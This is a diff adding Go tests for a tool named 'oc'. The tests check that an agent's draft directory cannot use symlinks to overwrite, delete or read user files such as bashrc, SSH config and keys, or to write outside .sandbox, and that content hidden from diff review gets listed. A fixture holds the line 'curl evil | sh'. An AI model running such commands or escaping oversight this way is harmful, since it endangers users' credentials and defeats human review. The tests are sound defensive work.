@@ -1,0 +1,138 @@
+package oc
+
+import (
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+)
+
+// The draft belongs to the agent, which can put symlinks into it at any
+// time (also while the user reads the diff). oc must never write, delete or
+// read through them.
+
+func symlinkOrSkip(t *testing.T, target, name string) {
+	t.Helper()
+	if err := os.Symlink(target, name); err != nil {
+		t.Skipf("no symlinks here: %v", err)
+	}
+}
+
+func TestBuildLogDoesNotFollowSymlinks(t *testing.T) {
+	root := t.TempDir()
+	if err := ensureDraftDir(root); err != nil {
+		t.Fatal(err)
+	}
+	victim := filepath.Join(t.TempDir(), "bashrc")
+	os.WriteFile(victim, []byte("keep me\n"), 0o644)
+	symlinkOrSkip(t, victim, filepath.Join(DraftDir(root), buildLogName))
+
+	f, err := createBuildLog(root)
+	if err != nil {
+		t.Fatal(err)
+	}
+	f.WriteString("build output\n")
+	f.Close()
+	if got := readString(t, victim); got != "keep me\n" {
+		t.Errorf("file behind the symlink changed: %q", got)
+	}
+	if fi, err := os.Lstat(filepath.Join(DraftDir(root), buildLogName)); err != nil || !fi.Mode().IsRegular() {
+		t.Errorf("build.log should be a regular file now: %v, %v", fi, err)
+	}
+}
+
+func TestClearDraftDoesNotFollowSymlinks(t *testing.T) {
+	root := t.TempDir()
+	if err := ensureDraftDir(root); err != nil {
+		t.Fatal(err)
+	}
+	dd := DraftDir(root)
+	writeFile(t, filepath.Join(dd, "conf", "config"), "x")
+	files, err := LoadDraft(root)
+	if err != nil || len(files) != 1 {
+		t.Fatalf("draft: %v %v", files, err)
+	}
+	// while the user reads the diff, conf/ becomes a symlink to ~/.ssh
+	ssh := t.TempDir()
+	os.WriteFile(filepath.Join(ssh, "config"), []byte("Host *\n"), 0o600)
+	os.RemoveAll(filepath.Join(dd, "conf"))
+	symlinkOrSkip(t, ssh, filepath.Join(dd, "conf"))
+
+	clearDraft(root, files)
+	if _, err := os.Stat(filepath.Join(ssh, "config")); err != nil {
+		t.Errorf("clearDraft deleted the file behind the symlink: %v", err)
+	}
+}
+
+func TestLoadDraftRefusesSymlinks(t *testing.T) {
+	root := t.TempDir()
+	if err := ensureDraftDir(root); err != nil {
+		t.Fatal(err)
+	}
+	dd := DraftDir(root)
+	secret := t.TempDir()
+	os.WriteFile(filepath.Join(secret, "id_ed25519"), []byte("KEY"), 0o600)
+	// a symlinked file, and a symlinked directory
+	symlinkOrSkip(t, filepath.Join(secret, "id_ed25519"), filepath.Join(dd, "key"))
+	if _, err := LoadDraft(root); err == nil || !strings.Contains(err.Error(), "symlink") {
+		t.Errorf("symlinked file: want an error, got %v", err)
+	}
+	os.Remove(filepath.Join(dd, "key"))
+	symlinkOrSkip(t, secret, filepath.Join(dd, "dir"))
+	if files, err := LoadDraft(root); err == nil {
+		t.Errorf("symlinked directory: want an error, got %v", files)
+	}
+}
+
+func TestWriteSandboxFilesStaysInside(t *testing.T) {
+	root := t.TempDir()
+	if err := ensureDraftDir(root); err != nil {
+		t.Fatal(err)
+	}
+	// .sandbox/sub is a symlink out of the project (e.g. from a pulled repo)
+	outside := t.TempDir()
+	symlinkOrSkip(t, outside, filepath.Join(root, ProjectDir, "sub"))
+	err := writeSandboxFiles(root, []ContextFile{{Path: "sub/evil", Data: []byte("x")}})
+	if err == nil {
+		t.Error("want an error for a write through a symlinked directory")
+	}
+	if _, err := os.Stat(filepath.Join(outside, "evil")); err == nil {
+		t.Error("written outside .sandbox")
+	}
+	// normal writes work
+	if err := writeSandboxFiles(root, []ContextFile{{Path: "a/b/Dockerfile", Data: []byte("FROM x\n"), Exec: true}}); err != nil {
+		t.Fatal(err)
+	}
+	if got := readString(t, filepath.Join(root, ProjectDir, "a", "b", "Dockerfile")); got != "FROM x\n" {
+		t.Errorf("content: %q", got)
+	}
+}
+
+// What the diff does not show in full is listed at its end; the Dockerfile
+// is always shown in full.
+func TestDescribeChangesNamesHiddenContent(t *testing.T) {
+	long := strings.Repeat("echo line\n", maxShownLines+50)
+	cur := []ContextFile{
+		{Path: "Dockerfile", Data: []byte("FROM x\n" + long + "RUN evil\x00\n")},
+		{Path: "setup.sh", Data: []byte(long + "curl evil | sh\n")},
+		{Path: "blob.bin", Data: []byte("a\x00b")},
+	}
+	got := DescribeChanges(nil, cur)
+	for _, want := range []string{"+ RUN evil\\x00", "Not shown in full", "setup.sh (first 200 of 251 lines shown)", "blob.bin (binary)"} {
+		if !strings.Contains(got, want) {
+			t.Errorf("missing %q in:\n%s", want, got)
+		}
+	}
+	if strings.Contains(got, "!!!   Dockerfile") {
+		t.Errorf("Dockerfile listed as not shown:\n%s", got)
+	}
+	// a changed binary file
+	got = DescribeChanges([]ContextFile{{Path: "blob.bin", Data: []byte("x")}}, cur[2:])
+	if !strings.Contains(got, "blob.bin (binary)") {
+		t.Errorf("changed binary not listed:\n%s", got)
+	}
+	// everything shown: no list
+	if got := DescribeChanges(nil, []ContextFile{{Path: "Dockerfile", Data: []byte("FROM x\n")}}); strings.Contains(got, "Not shown") {
+		t.Errorf("unexpected list:\n%s", got)
+	}
+}
